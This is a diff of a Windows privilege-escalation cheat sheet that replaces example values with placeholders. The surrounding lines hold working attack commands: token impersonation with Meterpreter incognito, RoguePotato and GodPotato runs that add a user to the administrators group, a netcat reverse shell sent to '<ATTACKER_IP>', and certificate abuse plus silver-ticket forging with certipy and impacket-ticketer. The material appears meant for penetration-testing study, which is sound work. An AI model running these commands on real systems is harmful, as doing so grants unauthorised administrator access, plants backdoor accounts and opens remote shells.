@@ -14,7 +14,7 @@ Windows tokens are temporary keys that maintain an authenticated session so a us
 ```text
 load incognito
 list_tokens -u
-impersonate_token ATTACKDEFENSE\\Administrator
+impersonate_token <DOMAIN>\<USERNAME>
 getuid
 ```
 
@@ -96,7 +96,7 @@ socat tcp-listen:135,reuseaddr,fork tcp:<VICTIM_IP>:9999
 ```
 
 ```cmd
-.\RoguePotato.exe -r <ATTACKER_IP> -e "cmd /c net user hacker Pass@123 /add" -l 9999
+.\RoguePotato.exe -r <ATTACKER_IP> -e "cmd /c net user <USERNAME> <PASSWORD> /add" -l 9999
 ```
 
 #### GenericPotato
@@ -117,7 +117,7 @@ socat tcp-listen:135,reuseaddr,fork tcp:<VICTIM_IP>:9999
 
 ```cmd
 .\GodPotato.exe -cmd "cmd /c whoami"
-.\GodPotato.exe -cmd "cmd /c net user hacker Pass@123 /add && net localgroup administrators hacker /add"
+.\GodPotato.exe -cmd "cmd /c net user <USERNAME> <PASSWORD> /add && net localgroup administrators <USERNAME> /add"
 .\GodPotato.exe -cmd "cmd /c nc.exe <ATTACKER_IP> 4444 -e cmd"
 ```
 
@@ -141,5 +141,5 @@ export KRB5CCNAME=ticket.ccache
 
 certipy req -k -target <CA_HOST> -ca <CA_NAME> -template Machine
 certipy auth -pfx machine.pfx -no-save
-impacket-ticketer -domain corp.local -domain-sid <SID> -spn "cifs/machine" -nthash <MACHINE_HASH> administrator
+impacket-ticketer -domain '<DOMAIN>' -domain-sid <SID> -spn 'cifs/<TARGET_HOST>' -nthash <NT_HASH> '<USERNAME>'
 ```
